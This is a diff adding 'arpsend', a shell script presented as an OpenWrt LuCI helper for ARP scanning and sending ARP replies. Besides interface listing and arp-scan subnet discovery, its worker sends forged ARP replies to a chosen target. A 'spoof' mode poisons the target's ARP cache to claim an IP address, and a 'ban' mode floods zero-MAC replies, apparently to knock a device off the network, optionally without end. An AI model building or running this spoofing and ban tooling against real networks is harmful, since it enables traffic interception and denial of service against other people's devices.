@@ -1,0 +1,504 @@
+#!/bin/sh
+# SPDX-License-Identifier: GPL-2.0-only
+#
+# arpsend - LuCI helper for ARP replies and IPv4 subnet scanning
+#
+# Uses arp-scan for ARP scanning and crafted ARP reply frames, and
+# iputils arping for resolving the gateway MAC address.
+
+ARPING="${ARPING:-/usr/bin/arping}"
+ARPSCAN="${ARPSCAN:-/usr/bin/arp-scan}"
+
+PID_FILE="/tmp/arpsend.pid"
+LOG_FILE="/tmp/arpsend.log"
+ZERO_MAC="00:00:00:00:00:00"
+
+log() {
+	printf '[%s] %s\n' "$(date '+%H:%M:%S')" "$*"
+}
+
+ip_valid() {
+	local ip=$1 oldifs a b c d n
+
+	case "$ip" in
+		''|*[!0-9.]*) return 1 ;;
+	esac
+
+	oldifs=$IFS
+	IFS=.
+	set -- $ip
+	IFS=$oldifs
+	[ $# -eq 4 ] || return 1
+
+	for n in "$@"; do
+		[ -n "$n" ] || return 1
+		[ ${#n} -le 3 ] || return 1
+		while [ ${#n} -gt 1 ] && [ "${n#0}" != "$n" ]; do
+			n=${n#0}
+		done
+		[ "$n" -ge 0 ] 2>/dev/null && [ "$n" -le 255 ] 2>/dev/null || return 1
+	done
+	return 0
+}
+
+mac_valid() {
+	printf '%s\n' "$1" | grep -Eiq '^([0-9a-f]{2}:){5}[0-9a-f]{2}$'
+}
+
+nonneg_int() {
+	case "$1" in
+		''|*[!0-9]*) return 1 ;;
+	esac
+	return 0
+}
+
+iface_mac() {
+	local m
+
+	[ -r "/sys/class/net/$1/address" ] || return 1
+	m=$(cat "/sys/class/net/$1/address" 2>/dev/null)
+	[ ${#m} -eq 17 ] || return 1
+	printf '%s' "$m" | tr 'A-F' 'a-f'
+}
+
+iface_cidr() {
+	ip -4 addr show dev "$1" 2>/dev/null |
+		awk '$1 == "inet" { print $2; exit }'
+}
+
+iface_gateway() {
+	local name=$1 best="" gwhex="" dev dest gw flags ref use metric mask mtu win irtt
+	local val a b c d
+
+	[ -r /proc/net/route ] || return 1
+
+	while read -r dev dest gw flags ref use metric mask mtu win irtt; do
+		[ "$dev" = "$name" ] || continue
+		[ "$dest" = "00000000" ] || continue
+		[ $((0x$flags & 2)) -ne 0 ] 2>/dev/null || continue
+
+		if [ -z "$best" ] || [ "$metric" -lt "$best" ]; then
+			best=$metric
+			gwhex=$gw
+		fi
+	done < /proc/net/route
+
+	[ -n "$gwhex" ] || return 1
+
+	val=$((0x$gwhex))
+	a=$((val & 255))
+	b=$(((val >> 8) & 255))
+	c=$(((val >> 16) & 255))
+	d=$(((val >> 24) & 255))
+	printf '%s.%s.%s.%s' "$a" "$b" "$c" "$d"
+}
+
+gw_mac_cached() {
+	local ip=$1 ifname=$2 addr hwtype flags hwaddr mask dev
+	local exact="" fallback=""
+
+	[ -r /proc/net/arp ] || return 1
+
+	while read -r addr hwtype flags hwaddr mask dev; do
+		[ "$addr" = "$ip" ] || continue
+		[ $((flags & 2)) -ne 0 ] 2>/dev/null || continue
+		[ -n "$hwaddr" ] && [ "$hwaddr" != "$ZERO_MAC" ] || continue
+
+		if [ "$dev" = "$ifname" ]; then
+			exact=$hwaddr
+			break
+		fi
+		[ -n "$fallback" ] || fallback=$hwaddr
+	done < /proc/net/arp
+
+	[ -n "$exact" ] && hwaddr=$exact || hwaddr=$fallback
+	[ -n "$hwaddr" ] || return 1
+	printf '%s' "$hwaddr" | tr 'A-F' 'a-f'
+}
+
+gw_mac_resolve() {
+	local ifname=$1 ip=$2 mac out
+
+	mac=$(gw_mac_cached "$ip" "$ifname") && [ -n "$mac" ] && {
+		printf '%s' "$mac"
+		return 0
+	}
+
+	[ -x "$ARPING" ] || return 1
+
+	out=$("$ARPING" -c 1 -w 3 -I "$ifname" "$ip" 2>/dev/null) || true
+	mac=$(printf '%s\n' "$out" |
+		sed -n 's/.*\[\([0-9A-Fa-f:]\{17\}\)\].*/\1/p' | head -n 1)
+	[ -n "$mac" ] || return 1
+	printf '%s' "$mac" | tr 'A-F' 'a-f'
+}
+
+fill_info() {
+	local name=$1 resolve=$2 cidr gw mac
+
+	info_name=$name
+	info_mac=$(iface_mac "$name" 2>/dev/null || true)
+	info_ip=""
+	info_prefix=0
+	info_gw=""
+	info_gw_mac=""
+
+	cidr=$(iface_cidr "$name")
+	if [ -n "$cidr" ]; then
+		info_ip=${cidr%/*}
+		if [ "$cidr" != "$info_ip" ]; then
+			info_prefix=${cidr#*/}
+			nonneg_int "$info_prefix" || info_prefix=0
+		fi
+	fi
+
+	gw=$(iface_gateway "$name" 2>/dev/null || true)
+	if [ -n "$gw" ]; then
+		info_gw=$gw
+		if [ "$resolve" = 1 ]; then
+			mac=$(gw_mac_resolve "$name" "$gw" 2>/dev/null || true)
+		else
+			mac=$(gw_mac_cached "$gw" "$name" 2>/dev/null || true)
+		fi
+		info_gw_mac=$mac
+	fi
+}
+
+print_iface_json() {
+	printf '{"name":"%s","mac":"%s","ip":"%s","prefix":%d,"gateway":"%s","gateway_mac":"%s"}' \
+		"$info_name" "$info_mac" "$info_ip" "$info_prefix" "$info_gw" "$info_gw_mac"
+}
+
+cmd_interfaces() {
+	local d name first=1
+
+	printf '['
+	for d in /sys/class/net/*; do
+		[ -d "$d" ] || continue
+		name=${d##*/}
+		[ "$name" = "lo" ] && continue
+
+		fill_info "$name" 0
+		[ "$first" = 1 ] || printf ','
+		first=0
+		print_iface_json
+	done
+	printf ']\n'
+}
+
+cmd_info() {
+	local ifname=$1
+
+	if [ -z "$ifname" ]; then
+		echo "missing interface name" >&2
+		return 1
+	fi
+	if [ ! -d "/sys/class/net/$ifname" ]; then
+		echo "interface $ifname does not exist" >&2
+		return 1
+	fi
+
+	fill_info "$ifname" 1
+	print_iface_json
+	printf '\n'
+}
+
+cmd_scan() {
+	local ifname=$1 cidr selfip tmp
+
+	if [ -z "$ifname" ]; then
+		echo "missing interface name" >&2
+		return 1
+	fi
+	if [ ! -d "/sys/class/net/$ifname" ]; then
+		echo "interface $ifname does not exist" >&2
+		return 1
+	fi
+
+	cidr=$(iface_cidr "$ifname")
+	if [ -z "$cidr" ]; then
+		echo "interface $ifname has no IPv4 address" >&2
+		return 1
+	fi
+	selfip=${cidr%/*}
+
+	if [ ! -x "$ARPSCAN" ]; then
+		echo "arp-scan not found at $ARPSCAN" >&2
+		return 1
+	fi
+
+	tmp="/tmp/arpsend-scan.$$"
+	if ! "$ARPSCAN" --interface="$ifname" --localnet --quiet --plain --ignoredups \
+		--format='${ip} ${mac}\n' >"$tmp"; then
+		rm -f "$tmp"
+		return 1
+	fi
+
+	awk -v self="$selfip" '
+		BEGIN { n = 0; printf "[" }
+		/^[0-9]+\.[0-9]+\.[0-9]+\.[0-9]+ / && NF >= 2 && $2 ~ /^[0-9a-fA-F:]+$/ {
+			if ($1 == self)
+				next
+			if (n++)
+				printf ","
+			printf "{\"ip\":\"%s\",\"mac\":\"%s\"}", $1, tolower($2)
+		}
+		END { print "]" }
+	' < "$tmp"
+	rm -f "$tmp"
+}
+
+is_running() {
+	local pid
+
+	[ -f "$PID_FILE" ] || return 1
+	pid=$(cat "$PID_FILE" 2>/dev/null)
+	[ -n "$pid" ] || return 1
+	kill -0 "$pid" 2>/dev/null
+}
+
+wait_interval() {
+	[ "$STOP" = 1 ] && return 0
+	sleep "$INTERVAL" &
+	SLEEP_PID=$!
+	wait "$SLEEP_PID" 2>/dev/null
+	SLEEP_PID=""
+}
+
+send_frame() {
+	local eth_dst=$1 eth_src=$2 sha=$3 tha=$4 tpa=$5 err rc
+
+	err=$("$ARPSCAN" --interface="$IFACE" --quiet --plain --ignoredups \
+		--retry=1 --timeout=10 --arpop=2 \
+		--arpsha="$sha" --arpspa="$SRC_IP" --arptha="$tha" \
+		--destaddr="$eth_dst" --srcaddr="$eth_src" \
+		"$tpa" 2>&1 >/dev/null)
+	rc=$?
+	if [ "$rc" -ne 0 ]; then
+		log "send failed (exit $rc): $err"
+		return 1
+	fi
+	return 0
+}
+
+on_term() {
+	STOP=1
+	if [ -n "$SLEEP_PID" ]; then
+		kill "$SLEEP_PID" 2>/dev/null
+	fi
+}
+
+cleanup_exit() {
+	local cur
+	cur=$(cat "$PID_FILE" 2>/dev/null)
+	[ "$cur" = "$$" ] && rm -f "$PID_FILE"
+}
+
+cmd_worker() {
+	local IFACE=$1 SRC_IP=$2 SRC_MAC=$3 DST_IP=$4 DST_MAC=$5
+	local MODE=$6 COUNT=$7 DURATION=$8 INTERVAL=$9 ZERO_SHA=${10}
+	local i=0 sha
+
+	STOP=0
+	SLEEP_PID=""
+	trap on_term TERM INT
+	trap '' HUP
+	trap cleanup_exit EXIT
+
+	log "interface: $IFACE"
+	log "mode: $MODE"
+	log "claim: $SRC_IP is at $SRC_MAC"
+	log "target: $DST_IP / $DST_MAC"
+
+	if [ "$MODE" = "ban" ]; then
+		log "phase 1: eth/tha $ZERO_MAC, sha $([ "$ZERO_SHA" = 1 ] && echo "$ZERO_MAC" || echo "$SRC_MAC")"
+		if [ "$DURATION" -gt 0 ]; then
+			log "duration: ${DURATION}s, interval: ${INTERVAL}s"
+		else
+			log "duration: infinite, interval: ${INTERVAL}s"
+		fi
+	else
+		if [ "$COUNT" -gt 0 ]; then
+			log "count: $COUNT, interval: ${INTERVAL}s"
+		else
+			log "count: infinite, interval: ${INTERVAL}s"
+		fi
+	fi
+
+	if [ "$MODE" = "ban" ]; then
+		if [ "$ZERO_SHA" = 1 ]; then
+			sha=$ZERO_MAC
+		else
+			sha=$SRC_MAC
+		fi
+
+		while [ "$STOP" = 0 ]; do
+			i=$((i + 1))
+			if ! send_frame "$ZERO_MAC" "$SRC_MAC" "$sha" "$ZERO_MAC" "$DST_IP"; then
+				log "failed, stopping"
+				exit 1
+			fi
+
+			if [ "$DURATION" -gt 0 ]; then
+				log "[$i/$DURATION] sent (eth/tha $ZERO_MAC)"
+				[ "$i" -ge "$DURATION" ] && break
+			else
+				log "[$i] sent (eth/tha $ZERO_MAC)"
+			fi
+			wait_interval
+		done
+
+		log "phase 2: final frame to $DST_MAC"
+		if ! send_frame "$DST_MAC" "$SRC_MAC" "$SRC_MAC" "$DST_MAC" "$DST_IP"; then
+			log "failed, stopping"
+			exit 1
+		fi
+		log "final frame sent"
+	else
+		while [ "$STOP" = 0 ]; do
+			i=$((i + 1))
+			if ! send_frame "$DST_MAC" "$SRC_MAC" "$SRC_MAC" "$DST_MAC" "$DST_IP"; then
+				log "failed, stopping"
+				exit 1
+			fi
+
+			if [ "$COUNT" -gt 0 ]; then
+				log "[$i/$COUNT] sent to $DST_IP / $DST_MAC"
+				[ "$i" -ge "$COUNT" ] && break
+			else
+				log "[$i] sent to $DST_IP / $DST_MAC"
+			fi
+			wait_interval
+		done
+	fi
+
+	if [ "$STOP" = 1 ]; then
+		log "stopped"
+	else
+		log "done"
+	fi
+}
+
+cmd_start() {
+	local ifname="" src_ip="" src_mac="" dst_ip="" dst_mac=""
+	local mode="spoof" count="0" duration="0" interval="1" zero_sha=0
+	local pid
+
+	while [ $# -gt 0 ]; do
+		case "$1" in
+			--iface) ifname=$2; shift 2 ;;
+			--src-ip) src_ip=$2; shift 2 ;;
+			--src-mac) src_mac=$2; shift 2 ;;
+			--dst-ip) dst_ip=$2; shift 2 ;;
+			--dst-mac) dst_mac=$2; shift 2 ;;
+			--mode) mode=$2; shift 2 ;;
+			--count) count=$2; shift 2 ;;
+			--duration) duration=$2; shift 2 ;;
+			--interval) interval=$2; shift 2 ;;
+			--zero-sha) zero_sha=1; shift ;;
+			*) echo "unknown option: $1" >&2; return 1 ;;
+		esac
+	done
+
+	[ -n "$ifname" ] || { echo "missing --iface" >&2; return 1; }
+	[ -n "$src_ip" ] || { echo "missing --src-ip" >&2; return 1; }
+	[ -n "$src_mac" ] || { echo "missing --src-mac" >&2; return 1; }
+	[ -n "$dst_ip" ] || { echo "missing --dst-ip" >&2; return 1; }
+	[ -n "$dst_mac" ] || { echo "missing --dst-mac" >&2; return 1; }
+
+	[ -d "/sys/class/net/$ifname" ] || { echo "interface $ifname does not exist" >&2; return 1; }
+	ip_valid "$src_ip" || { echo "invalid --src-ip" >&2; return 1; }
+	ip_valid "$dst_ip" || { echo "invalid --dst-ip" >&2; return 1; }
+	mac_valid "$src_mac" || { echo "invalid --src-mac" >&2; return 1; }
+	mac_valid "$dst_mac" || { echo "invalid --dst-mac" >&2; return 1; }
+	case "$mode" in spoof|ban) ;; *) echo "invalid --mode" >&2; return 1 ;; esac
+
+	nonneg_int "$count" || { echo "invalid --count" >&2; return 1; }
+	nonneg_int "$duration" || { echo "invalid --duration" >&2; return 1; }
+	nonneg_int "$interval" && [ "$interval" -ge 1 ] || {
+		echo "invalid --interval" >&2
+		return 1
+	}
+
+	if [ ! -x "$ARPSCAN" ]; then
+		echo "arp-scan not found at $ARPSCAN" >&2
+		return 1
+	fi
+
+	if is_running; then
+		echo "arpsend is already running" >&2
+		return 1
+	fi
+
+	: > "$LOG_FILE"
+	"$0" __worker "$ifname" "$src_ip" "$src_mac" "$dst_ip" "$dst_mac" \
+		"$mode" "$count" "$duration" "$interval" "$zero_sha" \
+		>>"$LOG_FILE" 2>&1 &
+	pid=$!
+	echo "$pid" > "$PID_FILE"
+	printf 'started (pid %s)\n' "$pid"
+}
+
+cmd_stop() {
+	local pid i
+
+	if ! is_running; then
+		rm -f "$PID_FILE"
+		echo "not running"
+		return 0
+	fi
+
+	pid=$(cat "$PID_FILE")
+	kill -TERM "$pid" 2>/dev/null
+
+	i=0
+	while kill -0 "$pid" 2>/dev/null && [ "$i" -lt 30 ]; do
+		sleep 0.1 2>/dev/null || sleep 1
+		i=$((i + 1))
+	done
+
+	if kill -0 "$pid" 2>/dev/null; then
+		kill -KILL "$pid" 2>/dev/null
+	fi
+	rm -f "$PID_FILE"
+	echo "stopped"
+}
+
+cmd_poll() {
+	if is_running; then
+		printf 'running\n'
+	else
+		printf 'stopped\n'
+	fi
+	[ -f "$LOG_FILE" ] && cat "$LOG_FILE"
+	return 0
+}
+
+usage() {
+	cat >&2 <<EOF
+Usage:
+  $0 interfaces
+  $0 info <iface>
+  $0 scan <iface>
+  $0 start --iface IF --src-ip IP --src-mac MAC --dst-ip IP --dst-mac MAC
+           [--mode spoof|ban] [--count N] [--duration SEC]
+           [--interval SEC] [--zero-sha]
+  $0 stop
+  $0 poll
+EOF
+}
+
+cmd=$1
+[ $# -gt 0 ] && shift
+
+case "$cmd" in
+	interfaces) cmd_interfaces ;;
+	info) cmd_info "${1:-}" ;;
+	scan) cmd_scan "${1:-}" ;;
+	start) cmd_start "$@" ;;
+	stop) cmd_stop ;;
+	poll) cmd_poll ;;
+	__worker) cmd_worker "$@" ;;
+	-h|--help) usage; exit 0 ;;
+	*) usage; exit 1 ;;
+esac
